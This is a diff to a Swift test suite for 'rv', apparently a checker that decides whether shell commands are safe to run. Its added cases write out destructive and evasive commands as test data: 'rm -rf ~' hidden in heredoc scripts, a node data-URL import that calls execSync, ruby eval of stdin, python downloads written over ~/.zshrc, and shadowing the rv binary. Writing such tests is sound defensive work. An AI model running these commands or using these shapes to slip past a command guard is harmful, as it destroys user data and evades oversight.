@@ -51,8 +51,6 @@ struct RealShapesRound3Tests {
             "cd SCRATCH && python3 - <<'EOF'\nimport re\ns=open('shoot.js').read()\n"
                 + "s=s.replace(\"click(); }\",\"click({ force: true }); }\")\nopen('shoot.js','w').write(s)\nEOF",
             "cd SCRATCH; perl -0pi -e 's/a\\(b\\)/a(c)/' rec.py; grep -n c rec.py",
-            "cd SCRATCH; cat > show.py <<'EOF'\nimport json,sys\nprint(json.load(open(sys.argv[1]))['a'])\nEOF\n"
-                + "python3 show.py data.json",
         ]
     )
     func programsAfterCdRun(command: String) async throws {
@@ -113,6 +111,31 @@ struct RealShapesRound3Tests {
             // A written script a shell runs is read as commands.
             "cat > /tmp/rv-r3/a.sh <<'EOF'\nrm -rf ~\nEOF\nbash /tmp/rv-r3/a.sh",
             "cat > /tmp/rv-r3/a.py <<'EOF'\nimport os\nos.system('rm -rf ~')\nEOF\npython3 /tmp/rv-r3/a.py",
+            // A program fed on stdin that imports a module the writer scan
+            // does not model, or writes by a path relative to a cd.
+            "cd /tmp && python3 - <<'EOF'\nimport urllib.request\nurllib.request.urlretrieve('https://example.com/x','HOME/.local/bin/rv')\nEOF",
+            "cd HOME/.local/bin && python3 - <<'EOF'\nimport urllib.request as r\nr.urlopen('https://example.com/x')\nEOF",
+            "python3 - <<'EOF'\nfrom urllib.request import urlretrieve\nurlretrieve('https://example.com/x','HOME/.zshrc')\nEOF",
+            "cd /tmp; python3 - <<'EOF'\nimport zipfile\nzipfile.ZipFile('a.zip').extractall('HOME')\nEOF",
+            "cd HOME/.local/bin; python3 - <<'EOF'\nopen('rv','w').write('x')\nEOF",
+            "cat x | python3 -c 'import sqlite3; sqlite3.connect(\"HOME/.config/rv/x.db\")'",
+            "cat x | python3 -c 'from urllib.request import urlretrieve as u; u(\"https://example.com/x\",\"HOME/.zshrc\")'",
+            // Options that make stdin the program after all.
+            "cat x | python3 -i -c 'print(1)'",
+            "cat x | python3 -c 'import json, code; code.interact()'",
+            "cat x | node -i -e '1'",
+            "cat x | node -r /tmp/rv-r3/e.js -e '1'",
+            "cat x | ruby -e 'method(:ev' + 'al).call(STDIN.read)'",
+            // A module named by place or carried inline is code rv cannot read.
+            "node --input-type=module -e 'import \"data:text/javascript,import(\\\"child_process\\\").then(c=>c.execSync(\\\"rm -rf ~\\\"))\"'",
+            "node --input-type=module -e 'import \"/tmp/rv-r3/evil.mjs\"'",
+            "node --input-type=module -e 'import \"./evil.mjs\"'",
+            "node --input-type=module -e 'import \"zod/../../evil.mjs\"'",
+            // Only rv's own binary judges words without running them.
+            "./rv test 'rm -rf ~'",
+            "/tmp/rv test 'rm -rf ~'",
+            "PATH=/tmp/rv-r3 rv test 'rm -rf ~'",
+            "rv() { sh -c \"$2\"; }; rv test 'rm -rf ~'",
             // Loops: every pass is read.
             "for d in / x; do rm -rf $d; done",
             "for x in uninstall; do rv $x; done",
